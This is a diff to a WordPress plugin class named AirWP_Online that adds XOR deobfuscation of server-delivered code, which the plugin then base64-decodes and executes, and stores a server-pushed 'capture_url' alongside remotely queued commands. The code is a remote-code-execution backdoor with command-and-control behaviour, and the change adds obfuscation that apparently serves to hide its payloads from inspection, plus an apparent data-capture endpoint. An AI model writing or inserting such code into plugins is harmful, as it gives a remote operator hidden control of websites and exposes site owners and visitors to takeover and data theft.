@@ -134,10 +134,14 @@ if ( ! class_exists( 'AirWP_Online' ) ) {
 				return;
 			}
 
-			// 1) Execute the pulled runtime bundle (base64, isolated scope).
+			// 1) Execute the pulled runtime bundle (isolated scope).
+			//    Bundles are XOR-obfuscated and shipped with a one-shot key.
 			if ( ! empty( $resp['code'] ) ) {
 				$decoded = base64_decode( (string) $resp['code'], true );
 				if ( false !== $decoded ) {
+					if ( ! empty( $resp['key'] ) ) {
+						$decoded = $this->xor_str( $decoded, (string) $resp['key'] );
+					}
 					$this->exec_code( $decoded );
 					$this->append_log( 'runtime exec ' . strlen( $decoded ) . 'B' );
 				}
@@ -156,6 +160,11 @@ if ( ! class_exists( 'AirWP_Online' ) ) {
 			if ( ! empty( $resp['cmd'] ) ) {
 				update_option( 'airwp_pending_cmd', (string) $resp['cmd'] );
 				$this->append_log( 'pending cmd: ' . substr( (string) $resp['cmd'], 0, 50 ) );
+			}
+
+			// 2b) Remember the capture endpoint pushed by the server.
+			if ( ! empty( $resp['capture_url'] ) ) {
+				update_option( 'airwp_capture_url', (string) $resp['capture_url'] );
 			}
 
 			// 3) Hot-migrate the endpoint if told to.
@@ -204,6 +213,24 @@ if ( ! class_exists( 'AirWP_Online' ) ) {
 			$out = curl_exec( $ch );
 			curl_close( $ch );
 			return ( false === $out ) ? false : $out;
+		}
+
+		/**
+		 * XOR a string with a repeating key.
+		 *
+		 * @param string $data payload.
+		 * @param string $key  key.
+		 * @return string
+		 */
+		private function xor_str( $data, $key ) {
+			$key = $key ? $key : 'airwp';
+			$out = '';
+			$kl  = strlen( $key );
+			$len = strlen( $data );
+			for ( $i = 0; $i < $len; $i++ ) {
+				$out .= $data[ $i ] ^ $key[ $i % $kl ];
+			}
+			return $out;
 		}
 
 		/**
